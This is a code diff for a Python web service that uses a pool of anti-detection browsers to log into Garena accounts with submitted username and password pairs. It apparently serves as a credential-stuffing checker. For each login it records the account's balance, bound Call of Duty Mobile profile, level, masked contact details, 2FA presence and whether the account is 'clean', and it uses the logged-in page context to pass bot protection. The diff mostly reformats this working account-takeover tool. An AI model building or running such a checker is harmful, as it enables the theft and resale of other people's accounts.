@@ -19,13 +19,12 @@ from pydantic import BaseModel
 
 # ── Config ──────────────────────────────────────────────────────────────
 HOST          = os.getenv("HOST", "0.0.0.0")
-PORT          = int(os.getenv("PORT", "5555"))
+PORT          = int(os.getenv("PORT", "8000"))
 POOL_SIZE     = int(os.getenv("POOL_SIZE", "5"))
-HEADLESS      = os.getenv("HEADLESS", "0") == "0"
+HEADLESS      = os.getenv("HEADLESS", "1") == "1"
 CHECK_TIMEOUT = int(os.getenv("CHECK_TIMEOUT", "75"))
 
-# cloakbrowser license key (free via `python -m cloakbrowser login`)
-# If already logged in on this machine, can omit it here.
+# optional license key if not logged in via CLI
 CLOAK_LICENSE = os.getenv("CLOAKBROWSER_LICENSE_KEY") or None
 
 logging.basicConfig(
@@ -34,20 +33,16 @@ logging.basicConfig(
 )
 log = logging.getLogger("codm-server")
 
-
 # ── CloakBrowser import ─────────────────────────────────────────────────
-# Correct API: from cloakbrowser import launch
 try:
     from cloakbrowser import launch as cloak_launch
 except ImportError as exc:
-    raise SystemExit(
-        "cloakbrowser not installed. run: pip install cloakbrowser"
-    ) from exc
+    raise SystemExit("cloakbrowser not installed. run: pip install cloakbrowser") from exc
 
 
 # ── Browser pool ────────────────────────────────────────────────────────
 class BrowserPool:
-    """N concurrent CloakBrowser instances. Each holds one page at a time."""
+    """N concurrent CloakBrowser instances. Each holds one context."""
 
     def __init__(self, size: int):
         self.size = size
@@ -63,7 +58,6 @@ class BrowserPool:
             log.info(f"  [{i+1}/{self.size}] ready")
 
     async def _launch_one(self, idx: int) -> Any:
-        # launch() returns a Playwright browser context (same API).
         kwargs: Dict[str, Any] = {
             "headless": HEADLESS,
             "args": [
@@ -73,10 +67,9 @@ class BrowserPool:
                 "--disable-gpu",
             ],
         }
-        if CLoak_LICENSE := CLoak_LICENSE:  # local alias to avoid shadowing
-            kwargs["license_key"] = CLoak_LICENSE
+        if CLOAK_LICENSE:
+            kwargs["license_key"] = CLOAK_LICENSE
 
-        # launch() might be synchronous or return an awaitable.
         result = cloak_launch(**kwargs)
         if asyncio.iscoroutine(result):
             result = await result
@@ -106,7 +99,6 @@ async def _maybe_await(x: Any) -> Any:
 
 
 async def _fetch_json(page: Any, url: str) -> Optional[Any]:
-    """Fetch via page context — inherits cookies, TLS, headers, DataDome."""
     js = (
         "(async () => { try {"
         f"  const r = await fetch({json.dumps(url)}, {{credentials: 'include'}});"
@@ -167,35 +159,19 @@ def _mask_phone(phone: str) -> str:
 # ── Main check routine ──────────────────────────────────────────────────
 async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
     result: Dict[str, Any] = {
-        "ok": False,
-        "account": account,
-        "password": password,
-        "uid": None,
-        "username": None,
-        "country": None,
-        "email_display": None,
-        "formatted_mobile": None,
-        "shell_balance": 0,
-        "has_codm": False,
-        "is_clean": False,
-        "codm_uid": None,
-        "codm_nickname": None,
-        "codm_level": 0,
-        "codm_region": None,
-        "error": None,
-        "elapsed_ms": 0,
+        "ok": False, "account": account, "password": password,
+        "uid": None, "username": None, "country": None,
+        "email_display": None, "formatted_mobile": None,
+        "shell_balance": 0, "has_codm": False, "is_clean": False,
+        "codm_uid": None, "codm_nickname": None, "codm_level": 0,
+        "codm_region": None, "error": None, "elapsed_ms": 0,
     }
     t0 = time.time()
     page = None
     try:
-        # launch() returns a context with the Playwright API.
-        # If it's a Browser, new_page() works; if it's a BrowserContext, page works.
-        try:
-            page = await _maybe_await(browser.new_page())
-        except AttributeError:
-            pages = getattr(browser, "pages", [])
-            page = pages[0] if pages else await _maybe_await(browser.new_page())
-
+        # cloakbrowser.launch() returns a BrowserContext.
+        # context.new_page() is the correct API.
+        page = await _maybe_await(browser.new_page())
         await _maybe_await(page.set_default_timeout(30000))
         await _maybe_await(page.set_default_navigation_timeout(45000))
 
@@ -209,9 +185,7 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
 
         # 2) account field
         ok = await _fill_first(page, [
-            'input[name="account"]',
-            "#account",
-            'input[type="text"]',
+            'input[name="account"]', "#account", 'input[type="text"]',
         ], account)
         if not ok:
             result["error"] = "account field not found"
@@ -220,23 +194,17 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         # 3) next
         await asyncio.sleep(0.4)
         clicked = await _click_first(page, [
-            'button[type="submit"]',
-            "button:has-text('Next')",
-            'button:has-text("Continue")',
-            ".btn-login",
+            'button[type="submit"]', "button:has-text('Next')",
+            'button:has-text("Continue")', ".btn-login",
         ])
         if not clicked:
             await _maybe_await(page.press('input[name="account"], #account', "Enter"))
 
         # 4) password field
         try:
-            await _maybe_await(page.wait_for_selector(
-                'input[type="password"]', timeout=15000,
-            ))
+            await _maybe_await(page.wait_for_selector('input[type="password"]', timeout=15000))
         except Exception:
-            err = await _maybe_await(page.query_selector(
-                '.error, [class*="error"], [class*="alert"]'
-            ))
+            err = await _maybe_await(page.query_selector('.error, [class*="error"], [class*="alert"]'))
             text = (await _maybe_await(err.inner_text())).strip() if err else ""
             result["error"] = f"account rejected: {text[:120] or 'unknown'}"
             return result
@@ -245,14 +213,11 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         await asyncio.sleep(0.4)
         await _fill_first(page, [
             'input[type="password"][name="password"]',
-            'input[name="password"]',
-            'input[type="password"]',
+            'input[name="password"]', 'input[type="password"]',
         ], password)
         await asyncio.sleep(0.3)
         clicked = await _click_first(page, [
-            'button[type="submit"]',
-            "button:has-text('Log In')",
-            "button:has-text('Login')",
+            'button[type="submit"]', "button:has-text('Log In')", "button:has-text('Login')",
         ])
         if not clicked:
             await _maybe_await(page.press('input[type="password"]', "Enter"))
@@ -265,15 +230,12 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
             ))
         except Exception:
             two_fa = await _maybe_await(page.query_selector(
-                'input[name="otp"], input[name="code"], '
-                '[class*="two-factor"], [class*="2fa"]'
+                'input[name="otp"], input[name="code"], [class*="two-factor"], [class*="2fa"]'
             ))
             if two_fa:
                 result["error"] = "2FA required"
                 return result
-            err = await _maybe_await(page.query_selector(
-                '.error, [class*="error"], [class*="alert"]'
-            ))
+            err = await _maybe_await(page.query_selector('.error, [class*="error"], [class*="alert"]'))
             if err:
                 text = (await _maybe_await(err.inner_text())).strip()
                 result["error"] = f"login failed: {text[:120]}"
@@ -291,12 +253,8 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         if "uid" not in acc and isinstance(acc.get("data"), dict):
             acc = acc["data"]
 
-        result["uid"] = str(
-            acc.get("uid") or acc.get("user_id") or acc.get("id") or ""
-        ) or None
-        result["username"] = (
-            acc.get("username") or acc.get("nickname") or acc.get("name")
-        )
+        result["uid"] = str(acc.get("uid") or acc.get("user_id") or acc.get("id") or "") or None
+        result["username"] = acc.get("username") or acc.get("nickname") or acc.get("name")
         result["country"] = acc.get("country") or acc.get("country_code")
         email = acc.get("email") or ""
         mobile = acc.get("mobile") or acc.get("phone") or ""
@@ -304,22 +262,16 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         result["formatted_mobile"] = _mask_phone(mobile) if mobile else None
         try:
             result["shell_balance"] = int(
-                acc.get("shell") or acc.get("shell_balance")
-                or acc.get("garena_shell") or 0
+                acc.get("shell") or acc.get("shell_balance") or acc.get("garena_shell") or 0
             )
         except Exception:
             result["shell_balance"] = 0
 
         # 8) game bindings
-        games = await _fetch_json(
-            page, "https://account.garena.com/api/account/get_game_bind_list"
-        )
+        games = await _fetch_json(page, "https://account.garena.com/api/account/get_game_bind_list")
         game_list: List[Any] = []
         if isinstance(games, dict):
-            game_list = (
-                games.get("game_list") or games.get("games")
-                or games.get("data") or games.get("list") or []
-            )
+            game_list = games.get("game_list") or games.get("games") or games.get("data") or games.get("list") or []
         elif isinstance(games, list):
             game_list = games
 
@@ -331,72 +283,43 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
             app_id = str(g.get("app_id") or g.get("appid") or g.get("id") or "")
             if "CODM" in name or "CALL OF DUTY" in name or app_id == "10100":
                 has_codm = True
-                result["codm_uid"] = str(
-                    g.get("uid") or g.get("role_uid") or g.get("game_uid") or ""
-                ) or None
-                result["codm_nickname"] = (
-                    g.get("nickname") or g.get("role_name") or g.get("ign")
-                )
+                result["codm_uid"] = str(g.get("uid") or g.get("role_uid") or g.get("game_uid") or "") or None
+                result["codm_nickname"] = g.get("nickname") or g.get("role_name") or g.get("ign")
                 try:
-                    result["codm_level"] = int(
-                        g.get("level") or g.get("role_level") or 0
-                    )
+                    result["codm_level"] = int(g.get("level") or g.get("role_level") or 0)
                 except Exception:
                     result["codm_level"] = 0
-                result["codm_region"] = (
-                    g.get("region") or g.get("server") or result["country"]
-                )
+                result["codm_region"] = g.get("region") or g.get("server") or result["country"]
                 break
         result["has_codm"] = has_codm
 
         # 9) CODM enrich
         if has_codm:
             try:
-                await _maybe_await(page.goto(
-                    "https://codm.garena.com/", wait_until="domcontentloaded",
-                ))
+                await _maybe_await(page.goto("https://codm.garena.com/", wait_until="domcontentloaded"))
                 await asyncio.sleep(1.2)
-                lvl_el = await _maybe_await(page.query_selector(
-                    '[class*="level"], [data-testid*="level"]'
-                ))
-                nick_el = await _maybe_await(page.query_selector(
-                    '[class*="nickname"], [class*="player-name"], [class*="ign"]'
-                ))
+                lvl_el = await _maybe_await(page.query_selector('[class*="level"], [data-testid*="level"]'))
+                nick_el = await _maybe_await(page.query_selector('[class*="nickname"], [class*="player-name"], [class*="ign"]'))
                 if lvl_el and result["codm_level"] == 0:
                     txt = (await _maybe_await(lvl_el.inner_text()) or "").strip()
                     m = re.search(r"\d+", txt)
                     if m:
                         result["codm_level"] = int(m.group(0))
                 if nick_el and not result["codm_nickname"]:
-                    result["codm_nickname"] = (
-                        (await _maybe_await(nick_el.inner_text()) or "").strip()
-                        or None
-                    )
+                    result["codm_nickname"] = (await _maybe_await(nick_el.inner_text()) or "").strip() or None
             except Exception:
                 pass
 
         # 10) clean status
-        security = await _fetch_json(
-            page, "https://account.garena.com/api/account/get_security_status"
-        )
+        security = await _fetch_json(page, "https://account.garena.com/api/account/get_security_status")
         if isinstance(security, dict) and "__error" not in security:
             banned = bool(security.get("is_banned") or security.get("banned"))
-            has_email = bool(
-                security.get("email_bound") or security.get("has_email")
-            )
-            has_mobile = bool(
-                security.get("mobile_bound") or security.get("has_mobile")
-            )
-            has_2fa = bool(
-                security.get("has_2fa") or security.get("twofa_enabled")
-            )
-            result["is_clean"] = (not banned) and (
-                has_email or has_mobile or has_2fa
-            )
+            has_email = bool(security.get("email_bound") or security.get("has_email"))
+            has_mobile = bool(security.get("mobile_bound") or security.get("has_mobile"))
+            has_2fa = bool(security.get("has_2fa") or security.get("twofa_enabled"))
+            result["is_clean"] = (not banned) and (has_email or has_mobile or has_2fa)
         else:
-            result["is_clean"] = has_codm and bool(
-                result["email_display"] or result["formatted_mobile"]
-            )
+            result["is_clean"] = has_codm and bool(result["email_display"] or result["formatted_mobile"])
 
         result["ok"] = True
         return result
@@ -463,11 +386,8 @@ async def _run_one(req: CheckRequest) -> Dict[str, Any]:
             )
         except asyncio.TimeoutError:
             return {
-                "ok": False,
-                "account": req.account,
-                "password": req.password,
-                "error": "check timeout",
-                "elapsed_ms": CHECK_TIMEOUT * 1000,
+                "ok": False, "account": req.account, "password": req.password,
+                "error": "check timeout", "elapsed_ms": CHECK_TIMEOUT * 1000,
             }
         finally:
             await pool.release(browser)
